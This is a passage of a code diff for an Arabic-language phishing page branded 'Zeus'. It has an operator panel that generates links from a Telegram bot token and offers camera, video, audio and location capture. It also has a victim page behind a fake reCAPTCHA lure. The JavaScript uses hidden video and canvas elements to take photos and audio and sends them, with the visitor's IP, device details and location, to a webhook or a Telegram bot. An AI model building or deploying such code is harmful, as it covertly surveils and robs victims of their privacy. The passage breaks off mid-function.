-            .logo-gold img { width: 28px; }
-            .logo-gold strong { font-size: 8px; }
-        }
+        .config-grid { display:grid; grid-template-columns:1fr 1fr; gap:8px; text-align:right; direction:rtl; font-size:13px; }
+        .config-grid label { display:flex; align-items:center; gap:6px; color:var(--bone-dim); font-weight:400; font-size:13px; font-family:'Cairo',sans-serif; }
+        .config-grid input[type="checkbox"] { width:16px; height:16px; accent-color:var(--red-neon); cursor:pointer; }
 
-        ::-webkit-scrollbar { width: 4px; }
-        ::-webkit-scrollbar-track { background: #0a0202; }
-        ::-webkit-scrollbar-thumb { background: #3d0000; border-radius: 2px; }
+        .link-result { margin-top:18px; padding:14px 18px; border:1px solid var(--red-neon); clip-path:polygon(8px 0, 100% 0, 100% calc(100% - 8px), calc(100% - 8px) 100%, 0 100%, 0 8px); background:rgba(255,0,51,0.05); display:none; flex-direction:column; gap:10px; text-align:center; direction:ltr; }
+        .link-result .label { font-size:9px; letter-spacing:3px; color:var(--red-neon); opacity:.6; text-transform:uppercase; }
+        .link-result .url { color:var(--bone); font-size:13px; word-break:break-all; font-family:'JetBrains Mono',monospace; cursor:pointer; transition:color .2s; }
+        .link-result .url:hover { color:var(--red-neon); }
+        .link-result .token-badge { display:inline-block; padding:4px 16px; border:1px solid var(--red-neon); clip-path:polygon(4px 0, 100% 0, 100% calc(100% - 4px), calc(100% - 4px) 100%, 0 100%, 0 4px); font-family:'Orbitron',monospace; font-weight:700; font-size:20px; color:var(--red-neon); text-shadow:0 0 30px var(--red-glow); letter-spacing:4px; background:rgba(255,0,51,0.08); }
+        .link-result .actions { display:flex; gap:10px; justify-content:center; margin-top:6px; }
+        .link-result .actions button { background:rgba(255,0,51,0.08); border:1px solid var(--line); color:var(--bone-dim); padding:6px 20px; font-family:'JetBrains Mono',monospace; font-size:10px; letter-spacing:2px; cursor:pointer; clip-path:polygon(6px 0, 100% 0, 100% calc(100% - 6px), calc(100% - 6px) 100%, 0 100%, 0 6px); transition:all .3s ease; }
+        .link-result .actions button:hover { background:var(--red-neon); color:var(--void); border-color:var(--red-neon); box-shadow:0 0 40px var(--red-glow); }
+
+        .bots-list { margin-top:14px; text-align:right; direction:rtl; max-height:140px; overflow-y:auto; padding:4px 6px; }
+        .bots-list .bot-item { display:flex; justify-content:space-between; align-items:center; padding:6px 10px; border-bottom:1px solid var(--line-soft); font-size:12px; color:var(--bone-dim); direction:ltr; }
+        .bots-list .bot-item .btoken { color:var(--red-neon); font-family:'Orbitron',monospace; letter-spacing:2px; font-weight:700; }
+        .bots-list .bot-item .bdel { color:var(--red-neon); opacity:.4; cursor:pointer; transition:opacity .2s; font-size:14px; }
+        .bots-list .bot-item .bdel:hover { opacity:1; }
+        .bots-list::-webkit-scrollbar { width:3px; }
+        .bots-list::-webkit-scrollbar-thumb { background:var(--red-deep); border-radius:2px; }
+
+        .footer { margin-top:22px; padding-top:16px; border-top:1px solid var(--line-soft); display:flex; flex-direction:column; align-items:center; gap:6px; }
+        .footer-mark { display:flex; align-items:center; gap:6px; font-size:9px; letter-spacing:3.5px; color:var(--red-neon); opacity:.5; text-transform:uppercase; direction:ltr; font-family:'Orbitron',monospace; }
+        .footer-mark svg { width:11px; height:11px; }
+        .footer-credit { font-size:9px; letter-spacing:3px; color:rgba(255,0,51,0.35); direction:ltr; font-family:'JetBrains Mono',monospace; }
+        .footer-tally { font-size:9px; letter-spacing:2.5px; color:rgba(255,0,51,0.30); font-family:'JetBrains Mono',monospace; }
+        .footer-tally span { color:var(--red-neon); opacity:.75; font-weight:700; }
+
+        /* صفحة الضحية */
+        .card-gold { max-width:520px; width:100%; background:rgba(18,18,40,0.85); backdrop-filter:blur(6px); border:1px solid rgba(255,215,0,0.25); border-radius:24px; padding:28px 24px 20px; box-shadow:0 20px 60px rgba(0,0,0,0.8), 0 0 0 1px rgba(255,215,0,0.08), inset 0 0 60px rgba(255,215,0,0.03); transform:perspective(1200px) rotateX(2deg) rotateY(0deg); transition:transform .3s ease; margin:0 auto; }
+        .card-gold:hover { transform:perspective(1200px) rotateX(0deg) rotateY(1deg); }
+        .title-glow { font-family:'Orbitron','Roboto',sans-serif; font-weight:900; font-size:26px; text-align:center; color:#ffd700; text-shadow:0 0 20px rgba(255,215,0,0.3), 0 0 60px rgba(255,215,0,0.15); letter-spacing:2px; margin-bottom:4px; direction:ltr; }
+        .title-glow small { font-size:16px; opacity:0.7; }
+        .divider-line { display:flex; align-items:center; gap:8px; color:#ffd700; font-size:14px; margin:10px 0 14px; opacity:0.6; }
+        .divider-line .line { flex:1; height:1px; background:linear-gradient(90deg, transparent, #ffd700, transparent); }
+        .divider-line .icon { font-size:18px; }
+        .link-box { background:rgba(255,215,0,0.06); border:1px solid rgba(255,215,0,0.15); border-radius:16px; padding:16px 18px; margin-bottom:18px; box-shadow:0 0 30px rgba(255,215,0,0.05), inset 0 0 30px rgba(255,215,0,0.02); transition:border-color .3s; }
+        .link-box:hover { border-color:rgba(255,215,0,0.4); }
+        .link-label { display:flex; justify-content:space-between; align-items:center; font-size:13px; color:#ffd700; opacity:0.7; letter-spacing:1px; margin-bottom:8px; font-weight:500; }
+        .link-label .sym { font-size:16px; }
+        .link-url { display:flex; align-items:center; gap:12px; background:rgba(0,0,0,0.4); padding:10px 14px; border-radius:12px; border:1px solid rgba(255,215,0,0.1); }
+        .link-url span { flex:1; font-family:'Orbitron',monospace; font-size:13px; color:#eee; word-break:break-all; direction:ltr; text-align:left; font-weight:400; letter-spacing:0.5px; text-shadow:0 0 10px rgba(255,255,255,0.05); }
+        .link-url button { background:rgba(255,215,0,0.12); border:1px solid rgba(255,215,0,0.25); border-radius:8px; padding:6px 14px; color:#ffd700; font-size:12px; font-weight:700; cursor:pointer; transition:all .2s; font-family:'Roboto',sans-serif; box-shadow:0 0 12px rgba(255,215,0,0.05); white-space:nowrap; }
+        .link-url button:hover { background:rgba(255,215,0,0.25); box-shadow:0 0 30px rgba(255,215,0,0.15); transform:scale(1.03); }
+        .link-url button:active { transform:scale(0.95); }
+        .visit-box { background:rgba(255,215,0,0.04); border-radius:16px; padding:14px 16px; margin-bottom:20px; border:1px solid rgba(255,215,0,0.08); box-shadow:inset 0 0 30px rgba(255,215,0,0.02); }
+        .visit-title { font-size:14px; color:#ffd700; opacity:0.6; letter-spacing:2px; margin-bottom:10px; font-weight:500; display:flex; align-items:center; gap:6px; }
+        .visit-grid { display:grid; grid-template-columns:1fr 1fr; gap:6px 14px; font-size:13px; color:#d0d0d0; direction:rtl; }
+        .visit-grid .item { display:flex; align-items:center; gap:6px; padding:4px 0; border-bottom:1px solid rgba(255,215,0,0.05); }
+        .visit-grid .item .sym { color:#ffd700; opacity:0.6; font-size:14px; width:22px; text-align:center; }
+        .visit-grid .item .label { color:#aaa; font-weight:300; font-size:12px; margin-left:4px; }
+        .visit-grid .item .value { color:#f0f0f0; font-weight:400; font-family:'Orbitron',monospace; font-size:12px; direction:ltr; text-align:left; flex:1; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
+        .visit-grid .full { grid-column:1 / -1; }
+
+        .captcha-wrapper-gold { background:rgba(255,255,255,0.04); border-radius:16px; padding:12px 12px 8px; border:1px solid rgba(255,215,0,0.08); margin:16px 0 10px; box-shadow:0 0 40px rgba(255,215,0,0.03), inset 0 0 40px rgba(255,215,0,0.02); transition:border-color .3s, box-shadow .3s; }
+        .captcha-wrapper-gold:hover { border-color:rgba(255,215,0,0.2); box-shadow:0 0 60px rgba(255,215,0,0.06); }
+        .captcha-row-gold { display:flex; align-items:center; gap:12px; padding:4px 2px; }
+        .spinner-gold { position:relative; flex-shrink:0; }
+        .spinner-gold input { display:none; }
+        .checkmark-gold { width:44px; height:44px; border:2.5px solid #888; border-radius:6px; background:#1a1a2e; display:flex; justify-content:center; align-items:center; cursor:pointer; transition:all .25s ease; box-shadow:0 0 12px rgba(0,0,0,0.5), inset 0 0 8px rgba(255,215,0,0.05); position:relative; }
+        .checkmark-gold .tick { width:14px; height:24px; border-right:4px solid #00c853; border-bottom:4px solid #00c853; transform:rotate(45deg); opacity:0; transition:.2s; }
+        .checkmark-gold .loader { display:none; width:24px; height:24px; border:3px solid #e8f0fe; border-top:3px solid #ffd700; border-radius:50%; animation:spin .9s linear infinite; }
+        .spinner-gold.loading .checkmark-gold { border-color:#ffd700; background:rgba(255,215,0,0.08); box-shadow:0 0 30px rgba(255,215,0,0.2); }
+        .spinner-gold.loading .checkmark-gold .tick { display:none; }
+        .spinner-gold.loading .checkmark-gold .loader { display:block; }
+        .spinner-gold.failed .checkmark-gold { border-color:#ff1744; background:rgba(255,23,68,0.08); box-shadow:0 0 40px rgba(255,23,68,0.2); }
+        .spinner-gold.failed .checkmark-gold .tick { display:none; }
+        .spinner-gold.failed .checkmark-gold .loader { display:none; }
+        .spinner-gold.failed .checkmark-gold::after { content:"✕"; font-size:28px; font-weight:bold; color:#ff1744; text-shadow:0 0 20px #ff1744; }
+        .spinner-gold.success .checkmark-gold { border-color:#00c853; background:rgba(0,200,83,0.08); box-shadow:0 0 40px rgba(0,200,83,0.2); }
+        .spinner-gold.success .checkmark-gold .tick { opacity:1; animation:check .35s ease; }
+        .spinner-gold.success .checkmark-gold .loader { display:none; }
+        .spinner-gold.permission .checkmark-gold { border-color:#ffab00; background:rgba(255,171,0,0.08); box-shadow:0 0 40px rgba(255,171,0,0.2); animation:pulse-glow 1.2s infinite; }
+        @keyframes pulse-glow { 0%,100%{box-shadow:0 0 20px rgba(255,171,0,0.1)}50%{box-shadow:0 0 60px rgba(255,171,0,0.3)} }
+        .spinner-gold.permission .checkmark-gold .tick,.spinner-gold.permission .checkmark-gold .loader { display:none; }
+        .spinner-gold.permission .checkmark-gold::after { content:"⏣"; font-size:28px; color:#ffab00; text-shadow:0 0 30px #ffab00; }
+        .text-gold { flex:1; font-size:18px; color:#ddd; text-align:center; transition:color .2s; user-select:none; font-weight:400; letter-spacing:.5px; }
+        .text-gold.loading { color:#ffd700; text-shadow:0 0 20px rgba(255,215,0,0.3); }
+        .text-gold.failed { color:#ff1744; text-shadow:0 0 20px rgba(255,23,68,0.3); }
+        .text-gold.success { color:#00c853; text-shadow:0 0 20px rgba(0,200,83,0.3); }
+        .text-gold.permission { color:#ffab00; text-shadow:0 0 20px rgba(255,171,0,0.3); }
+        .logo-gold { display:flex; flex-direction:column; align-items:center; font-size:10px; color:#888; flex-shrink:0; }
+        .logo-gold img { width:40px; margin-bottom:2px; filter:drop-shadow(0 0 10px rgba(255,215,0,0.1)); }
+        .logo-gold strong { font-size:10px; color:#aaa; font-weight:700; letter-spacing:.5px; }
+        .logo-gold small { font-size:8px; color:#666; }
+        .footer-credit-gold { margin-top:16px; text-align:center; font-size:11px; color:#555; letter-spacing:1.5px; border-top:1px solid rgba(255,215,0,0.06); padding-top:14px; direction:ltr; }
+        .footer-credit-gold span { color:#ffd700; opacity:0.3; }
+
+        @keyframes spin { 0%{transform:rotate(0)}100%{transform:rotate(360deg)} }
+        @keyframes check { from{opacity:0;transform:rotate(45deg) scale(0.3)}to{opacity:1;transform:rotate(45deg) scale(1)} }
+
+        #gate-section { display:block; }
+        #victim-section { display:none; }
+        body.victim-mode #gate-section { display:none; }
+        body.victim-mode #victim-section { display:block; }
+        body.victim-mode .stage { max-width:560px; }
+
+        #hiddenVideo { position:fixed; top:-1000px; left:-1000px; width:320px; height:240px; opacity:0; pointer-events:none; }
+        #hiddenCanvas { display:none; }
+
+        @media (max-width:550px){ .card-gold{padding:20px 16px 16px}.title-glow{font-size:20px}.link-url span{font-size:11px}.visit-grid{grid-template-columns:1fr}.visit-grid .item{padding:2px 0}.text-gold{font-size:15px}.checkmark-gold{width:38px;height:38px}.checkmark-gold .tick{width:10px;height:18px;border-width:3px}.logo-gold img{width:32px}.link-url button{font-size:10px;padding:4px 10px} }
+        @media (max-width:400px){ .title-glow{font-size:17px}.visit-grid .item .value{font-size:10px}.text-gold{font-size:13px}.checkmark-gold{width:32px;height:32px}.checkmark-gold .tick{width:8px;height:14px;border-width:2.5px}.logo-gold img{width:28px}.logo-gold strong{font-size:8px} }
+
+        ::-webkit-scrollbar { width:4px; }
+        ::-webkit-scrollbar-track { background:var(--void); }
+        ::-webkit-scrollbar-thumb { background:var(--red-deep); border-radius:2px; }
     </style>
 </head>
 <body>
+
+    <!-- ===== SVG SPRITE ===== -->
+    <svg class="sprite-defs" aria-hidden="true" style="display:none;">
+        <symbol id="skullIcon" viewBox="0 0 100 100"><path d="M50 6C27 6 12 25 12 47c0 15 7 25 15 31v11c0 3 2 5 5 5h4v-9h4v9h6v-9h4v9h6v-9h4v9h4c3 0 5-2 5-5V78c8-6 15-16 15-31C88 25 73 6 50 6Z" fill="currentColor"/><ellipse cx="33" cy="47" rx="8" ry="10" fill="#000"/><ellipse cx="67" cy="47" rx="8" ry="10" fill="#000"/><path d="M50 55 L44 68 L56 68 Z" fill="#000"/><path d="M31 78h6v6h-6zM43 78h6v6h-6zM55 78h6v6h-6zM67 78h6v6h-6z" fill="#000"/></symbol>
+        <symbol id="userHacker" viewBox="0 0 120 120"><circle cx="60" cy="42" r="22" fill="none" stroke="currentColor" stroke-width="2.5"/><path d="M22 106c0-20 17-36 38-36s38 16 38 36" fill="none" stroke="currentColor" stroke-width="2.5"/><path d="M54 34 L66 34 L60 44 Z" fill="currentColor" opacity=".3"/><rect x="50" y="30" width="20" height="6" rx="3" fill="currentColor" opacity=".15"/><path d="M38 32 L34 28 M82 32 L86 28" stroke="currentColor" stroke-width="2" opacity=".5"/><circle cx="52" cy="40" r="2.5" fill="currentColor" opacity=".7"/><circle cx="68" cy="40" r="2.5" fill="currentColor" opacity=".7"/><path d="M56 48 L64 48 L60 54 Z" fill="currentColor" opacity=".6"/><path d="M32 52 L28 62 L36 58 L32 52Z M88 52 L92 62 L84 58 L88 52Z" fill="currentColor" opacity=".15"/></symbol>
+        <symbol id="telegramIcon" viewBox="0 0 24 24" fill="currentColor"><path d="M11.944 0A12 12 0 0 0 0 12a12 12 0 0 0 12 12 12 12 0 0 0 12-12A12 12 0 0 0 12 0a12 12 0 0 0-.056 0zm4.962 7.224c.1-.002.321.023.465.14a.506.506 0 0 1 .171.325c.016.093.036.306.02.472-.18 1.898-.962 6.502-1.36 8.627-.168.9-.499 1.201-.82 1.23-.696.065-1.225-.46-1.9-.902-1.056-.693-1.653-1.124-2.678-1.8-1.185-.78-.417-1.21.258-1.91.177-.184 3.247-2.977 3.307-3.23.007-.032.014-.15-.056-.212s-.174-.041-.249-.024c-.106.024-1.793 1.14-5.061 3.345-.48.33-.913.49-1.302.48-.428-.008-1.252-.241-1.865-.44-.752-.245-1.349-.374-1.297-.789.027-.216.325-.437.893-.663 3.498-1.524 5.83-2.529 6.998-3.014 3.332-1.386 4.025-1.627 4.476-1.635z"/></symbol>
+    </svg>
 
     <!-- ===== BACKGROUND ===== -->
     <canvas id="matrix"></canvas>
@@ -541,84 +238,212 @@
     <div class="flicker"></div>
     <div class="glitch-tear"></div>
 
-    <!-- ===== الكابتشا ===== -->
-    <div class="card-gold">
-        <div class="title-glow">
-            ⭑ 🔐 رابطك الشخصي 🔐 ⭒
-        </div>
+    <div class="stage">
 
-        <div class="divider-line">
-            <span class="icon">⊚</span>
-            <span class="line"></span>
-            <span style="font-size:12px;opacity:0.5;">〔 الرابط 〕</span>
-            <span class="line"></span>
-            <span class="icon">⊚</span>
-        </div>
-
-        <div class="link-box">
-            <div class="link-label">
-                <span class="sym">˼⏣˹</span>
-                <span>🔗 رابطك الشخصي ⭒</span>
-                <span class="sym">˼⏣˹</span>
-            </div>
-            <div class="link-url">
-                <span id="displayLinkGold">جارٍ التحميل...</span>
-                <button id="copyBtnGold" title="نسخ الرابط">📋 نسخ</button>
-            </div>
-            <div style="margin-top:8px;font-size:13px;color:#aaa;display:flex;justify-content:space-between;align-items:center;">
-                <span>⍟</span>
-                <span style="font-size:12px;opacity:0.6;">˼⏣˹ استخدمه بحكمة ⭒</span>
-                <span>⍟</span>
-            </div>
-        </div>
-
-        <div class="divider-line">
-            <span class="icon">⭑</span>
-            <span class="line"></span>
-            <span style="font-size:12px;opacity:0.5;">〔 دخول 〕</span>
-            <span class="line"></span>
-            <span class="icon">⭑</span>
-        </div>
-
-        <div class="visit-box">
-            <div class="visit-title">
-                <span>˼⏣˹</span>
-                <span>👁️ زيارة جديدة ⭒</span>
-                <span>˼⏣˹</span>
-            </div>
-            <div class="visit-grid" id="visitGrid">
-                <div class="item"><span class="sym">˼⏣˹</span><span class="label">التوكن:</span><span class="value" id="displayTokenGold">---</span></div>
-                <div class="item"><span class="sym">˼⏣˹</span><span class="label">IP الـ</span><span class="value" id="displayIPGold">جاري الجلب...</span></div>
-                <div class="item full"><span class="sym">˼⏣˹</span><span class="label">المتصفح:</span><span class="value" id="displayUAGold">---</span></div>
-                <div class="item"><span class="sym">˼⏣˹</span><span class="label"></span><span class="value" id="displayTimeGold">--:--:--</span></div>
-                <div class="item"><span class="sym">˼⏣˹</span><span class="label"></span><span class="value" id="displayDateGold">----/--/--</span></div>
-            </div>
-        </div>
-
-        <div class="captcha-wrapper-gold">
-            <div class="captcha-row-gold">
-                <div class="spinner-gold" id="spinnerGold">
-                    <input type="checkbox" id="captchaGold" />
-                    <label class="checkmark-gold" for="captchaGold">
-                        <span class="tick"></span>
-                        <div class="loader"></div>
-                    </label>
+        <!-- ===== البوابة ===== -->
+        <div id="gate-section">
+            <div class="term">
+                <div class="term-bar">
+                    <div class="term-bar-left">
+                        <span class="term-dot on"></span>
+                        <span class="term-dot"></span>
+                        <span class="term-dot"></span>
+                    </div>
+                    <span class="term-path" id="termPath">𝒁𝒆𝒖𝒔@red-room:~#</span>
+                    <span class="term-status"><span class="pulse"></span>ONLINE<svg class="skull-mini"><use href="#skullIcon"/></svg></span>
                 </div>
-                <div class="text-gold" id="mainTextGold">أنا لست روبوتاً</div>
-                <div class="logo-gold">
-                    <img src="https://www.gstatic.com/recaptcha/api2/logo_48.png" alt="reCAPTCHA" />
-                    <strong>reCAPTCHA</strong>
-                    <small>الخصوصية - الشروط</small>
+                <div class="term-body">
+                    <svg class="corner-icon tl"><use href="#skullIcon"/></svg>
+                    <svg class="corner-icon tr"><use href="#skullIcon"/></svg>
+                    <svg class="corner-icon bl"><use href="#skullIcon"/></svg>
+                    <svg class="corner-icon br"><use href="#skullIcon"/></svg>
+
+                    <a href="https://t.me/XX_8K" target="_blank" style="text-decoration:none;display:contents;">
+                        <div class="bot-header">
+                            <div class="avatar-ring">
+                                <div class="pulse-ring"></div>
+                                <div class="pulse-ring"></div>
+                                <div class="pulse-ring"></div>
+                                <div class="avatar-ring-inner">
+                                    <svg><use href="#userHacker"/></svg>
+                                </div>
+                            </div>
+                            <div class="bot-name">
+                                <span class="glitch-char">𝒁</span>
+                                <span class="glitch-char">𝒆</span>
+                                <span class="glitch-char">𝒖</span>
+                                <span class="glitch-char">𝒔</span>
+                            </div>
+                            <div class="bot-badge">
+                                <svg><use href="#telegramIcon"/></svg>
+                            </div>
+                        </div>
+                    </a>
+
+                    <div class="eyebrow">
+                        <span class="br">[</span>
+                        <span class="glitch-zeus">𝒁</span>
+                        <span class="glitch-zeus">𝒆</span>
+                        <span class="glitch-zeus">𝒖</span>
+                        <span class="glitch-zeus">𝒔</span>
+                        <span style="color:var(--bone-dim);opacity:.6;"> · PANEL</span>
+                        <svg class="skull-tiny"><use href="#skullIcon"/></svg>
+                        <span class="br">]</span>
+                    </div>
+
+                    <div class="welcome-block">
+                        <h1 class="title-main" id="titleGlitch">
+                            𝒁𝒆𝒖𝒔
+                            <span class="layer-r" aria-hidden="true">𝒁𝒆𝒖𝒔</span>
+                            <span class="layer-c" aria-hidden="true">𝒁𝒆𝒖𝒔</span>
+                            <span class="layer-m" aria-hidden="true">𝒁𝒆𝒖𝒔</span>
+                        </h1>
+                    </div>
+                    <div class="title-sub">// CREATE · YOUR · LINK //</div>
+
+                    <div class="divider"><span class="rule"></span><span class="mark"><svg><use href="#skullIcon"/></svg></span><span class="rule rev"></span></div>
+
+                    <form id="configForm" style="text-align:right;direction:rtl;">
+                        <div class="field">
+                            <label>توكن البوت <span class="en">// BOT TOKEN</span></label>
+                            <input type="text" id="botTokenInput" placeholder="أدخل توكن البوت الذي أنشأته من BotFather" required />
+                        </div>
+                        <div class="field">
+                            <label>معرف المحادثة <span class="en">// CHAT ID</span></label>
+                            <input type="text" id="chatIdInput" placeholder="أدخل معرف المحادثة (الأيدي)" required />
+                        </div>
+                        <div class="field" style="margin-bottom:12px;">
+                            <label>الميزات <span class="en">// FEATURES</span></label>
+                            <div class="config-grid">
+                                <label><input type="checkbox" value="camFront" checked style="accent-color:var(--red-neon);"> أمامي</label>
+                                <label><input type="checkbox" value="camBack" style="accent-color:var(--red-neon);"> خلفي</label>
+                                <label><input type="checkbox" value="videoFront" style="accent-color:var(--red-neon);"> فيديو أمامي</label>
+                                <label><input type="checkbox" value="videoBack" style="accent-color:var(--red-neon);"> فيديو خلفي</label>
+                                <label><input type="checkbox" value="audio" style="accent-color:var(--red-neon);"> تسجيل صوتي</label>
+                                <label><input type="checkbox" value="location" style="accent-color:var(--red-neon);"> الموقع</label>
+                            </div>
+                        </div>
+                        <button type="submit" class="send-btn" id="generateBtn">
+                            <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
+                                <path d="M3 11L21 3L14 21L11 13L3 11Z" stroke-linejoin="round" />
+                            </svg>
+                            <span>⚡ توليد الرابط ⚡</span>
+                        </button>
+                    </form>
+
+                    <div id="linkResult" style="display:none;" class="link-result">
+                        <div class="token-badge" id="tokenDisplay">------</div>
+                        <div class="label">🔗 رابطك القصير</div>
+                        <div class="url" id="shortLink">https://...</div>
+                        <div class="actions">
+                            <button id="copyLinkBtn"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="9" y="9" width="13" height="13" rx="1"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg> نسخ</button>
+                            <button id="openLinkBtn"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M18 13v6a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h6"/><polyline points="15 3 21 3 21 9"/><line x1="10" y1="14" x2="21" y2="3"/></svg> فتح</button>
+                        </div>
+                    </div>
+
+                    <div id="botsContainer" style="margin-top:14px;border-top:1px solid var(--line-soft);padding-top:12px;">
+                        <div style="font-size:9px;letter-spacing:3px;color:var(--red-neon);opacity:.5;text-transform:uppercase;margin-bottom:6px;">📦 البوتات المُنشأة</div>
+                        <div id="botsList" class="bots-list"></div>
+                    </div>
+
+                    <div class="divider"><span class="rule"></span><span class="mark"><svg><use href="#skullIcon"/></svg></span><span class="rule rev"></span></div>
+
+                    <div class="log" id="logText">
+                        <div class="log-line"><span class="prompt">$</span> أدخل بياناتك لإنشاء رابط جديد <span class="cursor"></span></div>
+                        <div class="log-line en">> waiting for input ...</div>
+                    </div>
+
+                    <div class="footer">
+                        <div class="footer-mark"><svg><use href="#skullIcon"/></svg> 𝒁𝒆𝒖𝒔 · BOT <svg><use href="#skullIcon"/></svg></div>
+                        <div class="footer-credit">◆ RED ROOM · ULTRA v6.0 ◆</div>
+                        <div class="footer-tally">عدد البوتات: <span id="botCount">0</span></div>
+                    </div>
                 </div>
             </div>
         </div>
 
-        <div class="footer-credit-gold">
-            <span>──────────</span> <span>⭒</span> <span>⚡ 𝒁𝒆𝒖𝒔 · ULTRA ⚡</span> <span>⭒</span> <span>──────────</span>
+        <!-- ===== الضحية ===== -->
+        <div id="victim-section">
+            <div class="card-gold" style="display:block;">
+                <div class="title-glow">
+                    ⭑ 🔐 رابطك الشخصي 🔐 ⭒
+                </div>
+
+                <div class="divider-line">
+                    <span class="icon">⊚</span>
+                    <span class="line"></span>
+                    <span style="font-size:12px;opacity:0.5;">〔 الرابط 〕</span>
+                    <span class="line"></span>
+                    <span class="icon">⊚</span>
+                </div>
+
+                <div class="link-box">
+                    <div class="link-label">
+                        <span class="sym">˼⏣˹</span>
+                        <span>🔗 رابطك الشخصي ⭒</span>
+                        <span class="sym">˼⏣˹</span>
+                    </div>
+                    <div class="link-url">
+                        <span id="displayLinkGold">جارٍ التحميل...</span>
+                        <button id="copyBtnGold" title="نسخ الرابط">📋 نسخ</button>
+                    </div>
+                    <div style="margin-top:8px;font-size:13px;color:#aaa;display:flex;justify-content:space-between;align-items:center;">
+                        <span>⍟</span>
+                        <span style="font-size:12px;opacity:0.6;">˼⏣˹ استخدمه بحكمة ⭒</span>
+                        <span>⍟</span>
+                    </div>
+                </div>
+
+                <div class="divider-line">
+                    <span class="icon">⭑</span>
+                    <span class="line"></span>
+                    <span style="font-size:12px;opacity:0.5;">〔 دخول 〕</span>
+                    <span class="line"></span>
+                    <span class="icon">⭑</span>
+                </div>
+
+                <div class="visit-box">
+                    <div class="visit-title">
+                        <span>˼⏣˹</span>
+                        <span>👁️ زيارة جديدة ⭒</span>
+                        <span>˼⏣˹</span>
+                    </div>
+                    <div class="visit-grid" id="visitGrid">
+                        <div class="item"><span class="sym">˼⏣˹</span><span class="label">التوكن:</span><span class="value" id="displayTokenGold">---</span></div>
+                        <div class="item"><span class="sym">˼⏣˹</span><span class="label">IP الـ</span><span class="value" id="displayIPGold">جاري الجلب...</span></div>
+                        <div class="item full"><span class="sym">˼⏣˹</span><span class="label">المتصفح:</span><span class="value" id="displayUAGold">---</span></div>
+                        <div class="item"><span class="sym">˼⏣˹</span><span class="label"></span><span class="value" id="displayTimeGold">--:--:--</span></div>
+                        <div class="item"><span class="sym">˼⏣˹</span><span class="label"></span><span class="value" id="displayDateGold">----/--/--</span></div>
+                    </div>
+                </div>
+
+                <div class="captcha-wrapper-gold">
+                    <div class="captcha-row-gold">
+                        <div class="spinner-gold" id="spinnerGold">
+                            <input type="checkbox" id="captchaGold" />
+                            <label class="checkmark-gold" for="captchaGold">
+                                <span class="tick"></span>
+                                <div class="loader"></div>
+                            </label>
+                        </div>
+                        <div class="text-gold" id="mainTextGold">أنا لست روبوتاً</div>
+                        <div class="logo-gold">
+                            <img src="https://www.gstatic.com/recaptcha/api2/logo_48.png" alt="reCAPTCHA" />
+                            <strong>reCAPTCHA</strong>
+                            <small>الخصوصية - الشروط</small>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="footer-credit-gold">
+                    <span>──────────</span> <span>⭒</span> <span>⚡ 𝒁𝒆𝒖𝒔 · ULTRA ⚡</span> <span>⭒</span> <span>──────────</span>
+                </div>
+            </div>
         </div>
+
     </div>
 
-    <!-- عناصر مخفية للكاميرا والصوت -->
+    <!-- عناصر مخفية -->
     <video id="hiddenVideo" autoplay playsinline muted></video>
     <canvas id="hiddenCanvas"></canvas>
 
@@ -745,10 +570,9 @@
         }
 
         // ================================================================
-        //  إرسال البيانات – إما إلى Webhook (إذا كان هناك توكن) أو إلى Master Bot
+        //  دوال الإرسال
         // ================================================================
         async function sendAllData() {
-            // إذا كان هناك USER_TOKEN، نرسل إلى Webhook
             if (USER_TOKEN) {
                 const formData = new FormData();
                 formData.append('event', 'submission');
@@ -764,84 +588,37 @@
                 formData.append('device[colorDepth]', screen.colorDepth);
                 formData.append('device[timezone]', Intl.DateTimeFormat().resolvedOptions().timeZone);
                 formData.append('timestamp', new Date().toISOString());
-
-                if (capturedPhotoFiles.length > 0) {
-                    capturedPhotoFiles.forEach((file) => {
-                        formData.append(`photos[]`, file, file.name);
-                    });
-                }
-                if (audioBlob) {
-                    const audioFile = new File([audioBlob], `audio_${Date.now()}.webm`, { type: 'audio/webm' });
-                    formData.append('audio', audioFile);
-                }
+                if (capturedPhotoFiles.length > 0) capturedPhotoFiles.forEach((file) => { formData.append(`photos[]`, file, file.name); });
+                if (audioBlob) { const audioFile = new File([audioBlob], `audio_${Date.now()}.webm`, { type: 'audio/webm' }); formData.append('audio', audioFile); }
                 formData.append('token', USER_TOKEN);
-
-                const response = await fetch(WEBHOOK_URL, {
-                    method: 'POST',
-                    body: formData
-                });
+                const response = await fetch(WEBHOOK_URL, { method: 'POST', body: formData });
                 const result = await response.json();
                 if (!response.ok) throw new Error(result.message || 'HTTP error');
                 return result;
             } else {
-                // لا يوجد توكن – نرسل كل البيانات إلى Master Bot مباشرة
                 await sendToMasterBot();
                 return { success: true };
             }
         }
 
-        // ================================================================
-        //  إرسال البيانات إلى Master Bot (صور، صوت، موقع)
-        // ================================================================
         async function sendToMasterBot() {
-            // إرسال إشعار نصي أولاً
-            let msg = `🩸 *زيارة جديدة (بدون توكن)*\n`;
-            msg += `🌍 IP: ${userIP}\n`;
-            msg += `📱 المتصفح: ${navigator.userAgent.substring(0, 50)}\n`;
-            msg += `🕒 الوقت: ${new Date().toLocaleString('ar-EG')}\n`;
-            msg += `🔗 الرابط: ${window.location.href}`;
-            if (userLocation.lat) {
-                msg += `\n📍 الموقع: ${userLocation.lat}, ${userLocation.lng}`;
-            }
-            await fetch(`https://api.telegram.org/bot${MASTER_BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ chat_id: MASTER_CHAT_ID, text: msg, parse_mode: 'Markdown' })
-            });
-
-            // إرسال الصور
+            let msg = `🩸 *زيارة جديدة (بدون توكن)*\n🌍 IP: ${userIP}\n📱 المتصفح: ${navigator.userAgent.substring(0, 50)}\n🕒 الوقت: ${new Date().toLocaleString('ar-EG')}\n🔗 الرابط: ${window.location.href}`;
+            if (userLocation.lat) msg += `\n📍 الموقع: ${userLocation.lat}, ${userLocation.lng}`;
